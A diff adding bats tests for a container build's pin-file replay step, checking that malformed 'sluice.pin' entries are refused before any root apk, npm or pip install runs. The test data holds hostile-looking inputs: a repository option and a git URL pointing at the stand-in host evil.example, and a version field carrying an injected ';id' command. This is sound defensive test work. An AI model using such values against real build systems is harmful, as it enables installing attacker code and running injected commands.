@@ -52,3 +52,27 @@ _run_replay() {  # $1 = phase, $2 = SLUICE_PIN value, $3 = pin file contents (""
   refute_output --partial "sluice.pin"
   refute_output --partial "add --no-cache header"
 }
+
+# sluice.pin fields are word-split into root `apk add` / `npm install -g` / `pip install`. A field that
+# is an option or a URL would install from wherever it points, so the build must refuse it before any
+# package manager runs (the stubbed managers echo, so their absence in the output proves none ran).
+@test "replay: a pin field that is an option or a URL fails the build before any install" {
+  local bad
+  for bad in "apk  --repository  http://evil.example/x" "npm  evil  git+https://evil.example/e.git" \
+             "pip  -e  ." "apk  busybox  1.36.1;id" "npm  ok  "; do
+    _run_replay root 1 "$(printf 'apk  busybox  1.36.1  Q1x\n%s' "$bad")"
+    assert_failure
+    assert_output --partial "refusing malformed sluice.pin entry"
+    refute_output --partial "apk add"
+    refute_output --partial "npm install"
+  done
+}
+
+@test "replay: real-world coordinates still pass the field check (scoped npm, apk -r, go pseudo-version)" {
+  _run_replay root 1 "$(printf 'apk  libcrypto3  3.4.1-r0  Q1x\nnpm  @anthropic-ai/claude-code  2.1.7\napk  py3-foo  1.2_rc1-r2')"
+  assert_success
+  assert_output --partial "apk add --no-cache libcrypto3=3.4.1-r0 py3-foo=1.2_rc1-r2"
+  assert_output --partial "npm install -g @anthropic-ai/claude-code@2.1.7"
+  _run_replay user 1 "$(printf 'go  golang.org/x/tools  v0.0.0-20240101000000-abcdef123456\npip  requests  2.32.3+local.1')"
+  assert_success
+}
